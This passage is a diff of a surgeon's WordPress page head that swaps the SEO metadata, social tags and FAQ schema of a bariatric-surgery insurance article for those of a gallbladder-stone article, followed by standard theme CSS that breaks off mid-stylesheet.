@@ -1,3 +1,6 @@
+<?php
+// Clean extensionless URL page
+?>
 <!DOCTYPE html>
 <html lang="en" prefix="og: https://ogp.me/ns#">
 <head>
@@ -7,38 +10,40 @@
 		<style>img:is([sizes="auto" i], [sizes^="auto," i]) { contain-intrinsic-size: 3000px 1500px }</style>
 	
 <!-- Search Engine Optimization by Rank Math - https://rankmath.com/ -->
-<title>Is Bariatric Surgery Covered by Insurance? {2026 Guide}</title>
-<meta name="description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options."/>
+<title>Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal</title>
+<meta name="description" content="So, which size of gallbladder stone is dangerous? Is it the giant ones that need urgent attention—or the tiny ones that escape and cause chaos?"/>
 <meta name="robots" content="follow, index, max-snippet:-1, max-video-preview:-1, max-image-preview:large"/>
-<link rel="canonical" href="/is-bariatric-surgery-covered-by-insurance/" />
+<link rel="canonical" href="/which-size-of-gallbladder-stone-is-dangerous/" />
 <meta property="og:locale" content="en_US" />
 <meta property="og:type" content="article" />
-<meta property="og:title" content="Is Bariatric Surgery Covered by Insurance? {2026 Guide}" />
-<meta property="og:description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options." />
-<meta property="og:url" content="https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/" />
+<meta property="og:title" content="Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal" />
+<meta property="og:description" content="So, which size of gallbladder stone is dangerous? Is it the giant ones that need urgent attention—or the tiny ones that escape and cause chaos?" />
+<meta property="og:url" content="https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/" />
 <meta property="og:site_name" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="health insurance for bariatric surgery" />
-<meta property="article:tag" content="Is Bariatric Surgery Covered by Insurance" />
-<meta property="article:tag" content="is bariatric surgery covered by insurance in india" />
-<meta property="article:section" content="Bariatric Surgery" />
-<meta property="og:updated_time" content="2026-04-29T10:35:59+00:00" />
-<meta property="og:image" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
-<meta property="og:image:secure_url" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
-<meta property="og:image:width" content="1200" />
-<meta property="og:image:height" content="675" />
-<meta property="og:image:alt" content="Is Bariatric Surgery Covered by Insurance" />
-<meta property="og:image:type" content="image/jpeg" />
-<meta property="article:published_time" content="2026-04-29T10:31:40+00:00" />
-<meta property="article:modified_time" content="2026-04-29T10:35:59+00:00" />
+<meta property="article:tag" content="Laparoscopic Surgeon in Delhi NCR" />
+<meta property="article:tag" content="Gallbladder Surgeon in Delhi" />
+<meta property="article:tag" content="maximum size of gallbladder stone in mm" />
+<meta property="article:tag" content="what is the maximum size of gallbladder stone" />
+<meta property="article:tag" content="Which Size of Gallbladder Stone Is Dangerous" />
+<meta property="article:section" content="Blog" />
+<meta property="og:updated_time" content="2025-07-03T06:39:05+00:00" />
+<meta property="og:image" content="/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp" />
+<meta property="og:image:secure_url" content="/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp" />
+<meta property="og:image:width" content="800" />
+<meta property="og:image:height" content="600" />
+<meta property="og:image:alt" content="which size of gallbladder stone is dangerous" />
+<meta property="og:image:type" content="image/webp" />
+<meta property="article:published_time" content="2025-06-25T09:59:07+00:00" />
+<meta property="article:modified_time" content="2025-07-03T06:39:05+00:00" />
 <meta name="twitter:card" content="summary_large_image" />
-<meta name="twitter:title" content="Is Bariatric Surgery Covered by Insurance? {2026 Guide}" />
-<meta name="twitter:description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options." />
-<meta name="twitter:image" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
+<meta name="twitter:title" content="Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal" />
+<meta name="twitter:description" content="So, which size of gallbladder stone is dangerous? Is it the giant ones that need urgent attention—or the tiny ones that escape and cause chaos?" />
+<meta name="twitter:image" content="/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp" />
 <meta name="twitter:label1" content="Written by" />
 <meta name="twitter:data1" content="admin09" />
 <meta name="twitter:label2" content="Time to read" />
-<meta name="twitter:data2" content="5 minutes" />
-<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg","url":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg","width":"1200","height":"675","caption":"Is Bariatric Surgery Covered by Insurance","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","datePublished":"2026-04-29T10:31:40+00:00","dateModified":"2026-04-29T10:35:59+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458460844","name":"Is bariatric surgery covered by insurance?","acceptedAnswer":{"@type":"Answer","text":"Yes, most health insurance policies cover it if it is medically necessary."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458476967","name":"What is the BMI requirement?","acceptedAnswer":{"@type":"Answer","text":"Usually:<br>BMI \u2265 40, or<br>BMI \u2265 35 with health conditions"}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458489753","name":"Does insurance cover the full cost?","acceptedAnswer":{"@type":"Answer","text":"Not always. It depends on your policy and coverage limits."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458501284","name":"Is bariatric surgery considered cosmetic?","acceptedAnswer":{"@type":"Answer","text":"No, when done for health reasons, it is a medical treatment."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458524618","name":"Can insurance claims be rejected?","acceptedAnswer":{"@type":"Answer","text":"Yes, if the eligibility criteria are not met or the documents are incomplete."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458530274","name":"Should I consult a specialist before applying?","acceptedAnswer":{"@type":"Answer","text":"Yes, consulting an expert like <strong><a href=\"https://pawanindralal.com/\">Dr. Pawanindra Lal</a></strong> helps improve approval chances and ensures proper guidance."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","keywords":"bariatric surgery","datePublished":"2026-04-29T10:31:40+00:00","dateModified":"2026-04-29T10:35:59+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage"},"image":{"@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage"}}]}</script>
+<meta name="twitter:data2" content="10 minutes" />
+<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp","url":"/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp","width":"800","height":"600","caption":"which size of gallbladder stone is dangerous","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/","name":"Which Size of Gallbladder Stone Is Dangerous?"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#webpage","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/","name":"Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal","datePublished":"2025-06-25T09:59:07+00:00","dateModified":"2025-07-03T06:39:05+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524427465","name":"Q1: What size of gallbladder stone is dangerous?","acceptedAnswer":{"@type":"Answer","text":"Even stones as small as 2\u20134 mm can be dangerous if they move into the bile duct. Larger stones (&gt;15 mm) can lead to long-term complications like gallbladder wall damage or even rare malignancies."}},{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524445921","name":"Q2: What is the maximum size of gallbladder stone in mm recorded?","acceptedAnswer":{"@type":"Answer","text":"Some stones have grown to over 100 mm (10 cm) in extreme, chronic cases, but stones above 20\u201325 mm are already considered large and potentially dangerous."}},{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524461513","name":"Q3: Can small stones cause more trouble than big ones?","acceptedAnswer":{"@type":"Answer","text":"Yes. Small stones are more mobile and likely to slip into the common bile duct, leading to severe issues like pancreatitis or jaundice."}},{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524484862","name":"Q4: Does a large gallstone mean I have to undergo surgery?","acceptedAnswer":{"@type":"Answer","text":"Not always\u2014but in most cases, stones above 15\u201320 mm are removed to avoid long-term inflammation or complications. Your doctor may recommend surgery even if you are asymptomatic."}},{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524490441","name":"Q5: Is it possible to shrink gallstones with medication?","acceptedAnswer":{"@type":"Answer","text":"Only certain small cholesterol stones may respond to bile acid therapy, but it's a slow and often ineffective method. Most cases require surgical removal."}},{"@type":"Question","url":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#faq-question-1751524507992","name":"Q6: Are gallstones preventable?","acceptedAnswer":{"@type":"Answer","text":"While genetics and age play a role, lifestyle changes like healthy eating, weight control, and regular activity significantly reduce your risk."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal","keywords":"Gallbladder Stone","datePublished":"2025-06-25T09:59:07+00:00","dateModified":"2025-07-03T06:39:05+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"So, which size of gallbladder stone is dangerous? Is it the giant ones that need urgent attention\u2014or the tiny ones that escape and cause chaos?","name":"Which Size of Gallbladder Stone Is Dangerous? Dr. Pawanindra Lal","@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#webpage"},"image":{"@id":"/wp-content/uploads/2025/06/dt_140529_biliary_tract_pancreas_800x600.webp"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/#webpage"}}]}</script>
 <!-- /Rank Math WordPress SEO plugin -->
 
 <link rel='dns-prefetch' href='//fonts.googleapis.com' />
@@ -46,7 +51,7 @@
 <link href='https://fonts.gstatic.com' crossorigin='anonymous' rel='preconnect' />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Feed" href="/feed/" />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Comments Feed" href="/comments/feed/" />
-<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Is Bariatric Surgery Covered by Insurance? {2026 Guide} Comments Feed" href="/is-bariatric-surgery-covered-by-insurance/feed/" />
+<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Which Size of Gallbladder Stone Is Dangerous? Comments Feed" href="/which-size-of-gallbladder-stone-is-dangerous/feed/" />
 <script>
 window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/72x72\/","ext":".png","svgUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/svg\/","svgExt":".svg","source":{"concatemoji":"\/wp-includes\/js\/wp-emoji-release.min.js?ver=6.8.5"}};
 /*! This file is auto-generated */
@@ -162,9 +167,8 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 :root{--wp--preset--aspect-ratio--square: 1;--wp--preset--aspect-ratio--4-3: 4/3;--wp--preset--aspect-ratio--3-4: 3/4;--wp--preset--aspect-ratio--3-2: 3/2;--wp--preset--aspect-ratio--2-3: 2/3;--wp--preset--aspect-ratio--16-9: 16/9;--wp--preset--aspect-ratio--9-16: 9/16;--wp--preset--color--black: #000000;--wp--preset--color--cyan-bluish-gray: #abb8c3;--wp--preset--color--white: #ffffff;--wp--preset--color--pale-pink: #f78da7;--wp--preset--color--vivid-red: #cf2e2e;--wp--preset--color--luminous-vivid-orange: #ff6900;--wp--preset--color--luminous-vivid-amber: #fcb900;--wp--preset--color--light-green-cyan: #7bdcb5;--wp--preset--color--vivid-green-cyan: #00d084;--wp--preset--color--pale-cyan-blue: #8ed1fc;--wp--preset--color--vivid-cyan-blue: #0693e3;--wp--preset--color--vivid-purple: #9b51e0;--wp--preset--color--ast-global-color-0: var(--ast-global-color-0);--wp--preset--color--ast-global-color-1: var(--ast-global-color-1);--wp--preset--color--ast-global-color-2: var(--ast-global-color-2);--wp--preset--color--ast-global-color-3: var(--ast-global-color-3);--wp--preset--color--ast-global-color-4: var(--ast-global-color-4);--wp--preset--color--ast-global-color-5: var(--ast-global-color-5);--wp--preset--color--ast-global-color-6: var(--ast-global-color-6);--wp--preset--color--ast-global-color-7: var(--ast-global-color-7);--wp--preset--color--ast-global-color-8: var(--ast-global-color-8);--wp--preset--gradient--vivid-cyan-blue-to-vivid-purple: linear-gradient(135deg,rgba(6,147,227,1) 0%,rgb(155,81,224) 100%);--wp--preset--gradient--light-green-cyan-to-vivid-green-cyan: linear-gradient(135deg,rgb(122,220,180) 0%,rgb(0,208,130) 100%);--wp--preset--gradient--luminous-vivid-amber-to-luminous-vivid-orange: linear-gradient(135deg,rgba(252,185,0,1) 0%,rgba(255,105,0,1) 100%);--wp--preset--gradient--luminous-vivid-orange-to-vivid-red: linear-gradient(135deg,rgba(255,105,0,1) 0%,rgb(207,46,46) 100%);--wp--preset--gradient--very-light-gray-to-cyan-bluish-gray: linear-gradient(135deg,rgb(238,238,238) 0%,rgb(169,184,195) 100%);--wp--preset--gradient--cool-to-warm-spectrum: linear-gradient(135deg,rgb(74,234,220) 0%,rgb(151,120,209) 20%,rgb(207,42,186) 40%,rgb(238,44,130) 60%,rgb(251,105,98) 80%,rgb(254,248,76) 100%);--wp--preset--gradient--blush-light-purple: linear-gradient(135deg,rgb(255,206,236) 0%,rgb(152,150,240) 100%);--wp--preset--gradient--blush-bordeaux: linear-gradient(135deg,rgb(254,205,165) 0%,rgb(254,45,45) 50%,rgb(107,0,62) 100%);--wp--preset--gradient--luminous-dusk: linear-gradient(135deg,rgb(255,203,112) 0%,rgb(199,81,192) 50%,rgb(65,88,208) 100%);--wp--preset--gradient--pale-ocean: linear-gradient(135deg,rgb(255,245,203) 0%,rgb(182,227,212) 50%,rgb(51,167,181) 100%);--wp--preset--gradient--electric-grass: linear-gradient(135deg,rgb(202,248,128) 0%,rgb(113,206,126) 100%);--wp--preset--gradient--midnight: linear-gradient(135deg,rgb(2,3,129) 0%,rgb(40,116,252) 100%);--wp--preset--font-size--small: 13px;--wp--preset--font-size--medium: 20px;--wp--preset--font-size--large: 36px;--wp--preset--font-size--x-large: 42px;--wp--preset--spacing--20: 0.44rem;--wp--preset--spacing--30: 0.67rem;--wp--preset--spacing--40: 1rem;--wp--preset--spacing--50: 1.5rem;--wp--preset--spacing--60: 2.25rem;--wp--preset--spacing--70: 3.38rem;--wp--preset--spacing--80: 5.06rem;--wp--preset--shadow--natural: 6px 6px 9px rgba(0, 0, 0, 0.2);--wp--preset--shadow--deep: 12px 12px 50px rgba(0, 0, 0, 0.4);--wp--preset--shadow--sharp: 6px 6px 0px rgba(0, 0, 0, 0.2);--wp--preset--shadow--outlined: 6px 6px 0px -3px rgba(255, 255, 255, 1), 6px 6px rgba(0, 0, 0, 1);--wp--preset--shadow--crisp: 6px 6px 0px rgba(0, 0, 0, 1);}:root { --wp--style--global--content-size: var(--wp--custom--ast-content-width-size);--wp--style--global--wide-size: var(--wp--custom--ast-wide-width-size); }:where(body) { margin: 0; }.wp-site-blocks > .alignleft { float: left; margin-right: 2em; }.wp-site-blocks > .alignright { float: right; margin-left: 2em; }.wp-site-blocks > .aligncenter { justify-content: center; margin-left: auto; margin-right: auto; }:where(.wp-site-blocks) > * { margin-block-start: 24px; margin-block-end: 0; }:where(.wp-site-blocks) > :first-child { margin-block-start: 0; }:where(.wp-site-blocks) > :last-child { margin-block-end: 0; }:root { --wp--style--block-gap: 24px; }:root :where(.is-layout-flow) > :first-child{margin-block-start: 0;}:root :where(.is-layout-flow) > :last-child{margin-block-end: 0;}:root :where(.is-layout-flow) > *{margin-block-start: 24px;margin-block-end: 0;}:root :where(.is-layout-constrained) > :first-child{margin-block-start: 0;}:root :where(.is-layout-constrained) > :last-child{margin-block-end: 0;}:root :where(.is-layout-constrained) > *{margin-block-start: 24px;margin-block-end: 0;}:root :where(.is-layout-flex){gap: 24px;}:root :where(.is-layout-grid){gap: 24px;}.is-layout-flow > .alignleft{float: left;margin-inline-start: 0;margin-inline-end: 2em;}.is-layout-flow > .alignright{float: right;margin-inline-start: 2em;margin-inline-end: 0;}.is-layout-flow > .aligncenter{margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > .alignleft{float: left;margin-inline-start: 0;margin-inline-end: 2em;}.is-layout-constrained > .alignright{float: right;margin-inline-start: 2em;margin-inline-end: 0;}.is-layout-constrained > .aligncenter{margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > :where(:not(.alignleft):not(.alignright):not(.alignfull)){max-width: var(--wp--style--global--content-size);margin-left: auto !important;margin-right: auto !important;}.is-layout-constrained > .alignwide{max-width: var(--wp--style--global--wide-size);}body .is-layout-flex{display: flex;}.is-layout-flex{flex-wrap: wrap;align-items: center;}.is-layout-flex > :is(*, div){margin: 0;}body .is-layout-grid{display: grid;}.is-layout-grid > :is(*, div){margin: 0;}body{padding-top: 0px;padding-right: 0px;padding-bottom: 0px;padding-left: 0px;}a:where(:not(.wp-element-button)){text-decoration: none;}:root :where(.wp-element-button, .wp-block-button__link){background-color: #32373c;border-width: 0;color: #fff;font-family: inherit;font-size: inherit;line-height: inherit;padding: calc(0.667em + 2px) calc(1.333em + 2px);text-decoration: none;}.has-black-color{color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-color{color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-color{color: var(--wp--preset--color--white) !important;}.has-pale-pink-color{color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-color{color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-color{color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-color{color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-color{color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-color{color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-color{color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-color{color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-color{color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-color{color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-color{color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-color{color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-color{color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-color{color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-color{color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-color{color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-color{color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-color{color: var(--wp--preset--color--ast-global-color-8) !important;}.has-black-background-color{background-color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-background-color{background-color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-background-color{background-color: var(--wp--preset--color--white) !important;}.has-pale-pink-background-color{background-color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-background-color{background-color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-background-color{background-color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-background-color{background-color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-background-color{background-color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-background-color{background-color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-background-color{background-color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-background-color{background-color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-background-color{background-color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-background-color{background-color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-background-color{background-color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-background-color{background-color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-background-color{background-color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-background-color{background-color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-background-color{background-color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-background-color{background-color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-background-color{background-color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-background-color{background-color: var(--wp--preset--color--ast-global-color-8) !important;}.has-black-border-color{border-color: var(--wp--preset--color--black) !important;}.has-cyan-bluish-gray-border-color{border-color: var(--wp--preset--color--cyan-bluish-gray) !important;}.has-white-border-color{border-color: var(--wp--preset--color--white) !important;}.has-pale-pink-border-color{border-color: var(--wp--preset--color--pale-pink) !important;}.has-vivid-red-border-color{border-color: var(--wp--preset--color--vivid-red) !important;}.has-luminous-vivid-orange-border-color{border-color: var(--wp--preset--color--luminous-vivid-orange) !important;}.has-luminous-vivid-amber-border-color{border-color: var(--wp--preset--color--luminous-vivid-amber) !important;}.has-light-green-cyan-border-color{border-color: var(--wp--preset--color--light-green-cyan) !important;}.has-vivid-green-cyan-border-color{border-color: var(--wp--preset--color--vivid-green-cyan) !important;}.has-pale-cyan-blue-border-color{border-color: var(--wp--preset--color--pale-cyan-blue) !important;}.has-vivid-cyan-blue-border-color{border-color: var(--wp--preset--color--vivid-cyan-blue) !important;}.has-vivid-purple-border-color{border-color: var(--wp--preset--color--vivid-purple) !important;}.has-ast-global-color-0-border-color{border-color: var(--wp--preset--color--ast-global-color-0) !important;}.has-ast-global-color-1-border-color{border-color: var(--wp--preset--color--ast-global-color-1) !important;}.has-ast-global-color-2-border-color{border-color: var(--wp--preset--color--ast-global-color-2) !important;}.has-ast-global-color-3-border-color{border-color: var(--wp--preset--color--ast-global-color-3) !important;}.has-ast-global-color-4-border-color{border-color: var(--wp--preset--color--ast-global-color-4) !important;}.has-ast-global-color-5-border-color{border-color: var(--wp--preset--color--ast-global-color-5) !important;}.has-ast-global-color-6-border-color{border-color: var(--wp--preset--color--ast-global-color-6) !important;}.has-ast-global-color-7-border-color{border-color: var(--wp--preset--color--ast-global-color-7) !important;}.has-ast-global-color-8-border-color{border-color: var(--wp--preset--color--ast-global-color-8) !important;}.has-vivid-cyan-blue-to-vivid-purple-gradient-background{background: var(--wp--preset--gradient--vivid-cyan-blue-to-vivid-purple) !important;}.has-light-green-cyan-to-vivid-green-cyan-gradient-background{background: var(--wp--preset--gradient--light-green-cyan-to-vivid-green-cyan) !important;}.has-luminous-vivid-amber-to-luminous-vivid-orange-gradient-background{background: var(--wp--preset--gradient--luminous-vivid-amber-to-luminous-vivid-orange) !important;}.has-luminous-vivid-orange-to-vivid-red-gradient-background{background: var(--wp--preset--gradient--luminous-vivid-orange-to-vivid-red) !important;}.has-very-light-gray-to-cyan-bluish-gray-gradient-background{background: var(--wp--preset--gradient--very-light-gray-to-cyan-bluish-gray) !important;}.has-cool-to-warm-spectrum-gradient-background{background: var(--wp--preset--gradient--cool-to-warm-spectrum) !important;}.has-blush-light-purple-gradient-background{background: var(--wp--preset--gradient--blush-light-purple) !important;}.has-blush-bordeaux-gradient-background{background: var(--wp--preset--gradient--blush-bordeaux) !important;}.has-luminous-dusk-gradient-background{background: var(--wp--preset--gradient--luminous-dusk) !important;}.has-pale-ocean-gradient-background{background: var(--wp--preset--gradient--pale-ocean) !important;}.has-electric-grass-gradient-background{background: var(--wp--preset--gradient--electric-grass) !important;}.has-midnight-gradient-background{background: var(--wp--preset--gradient--midnight) 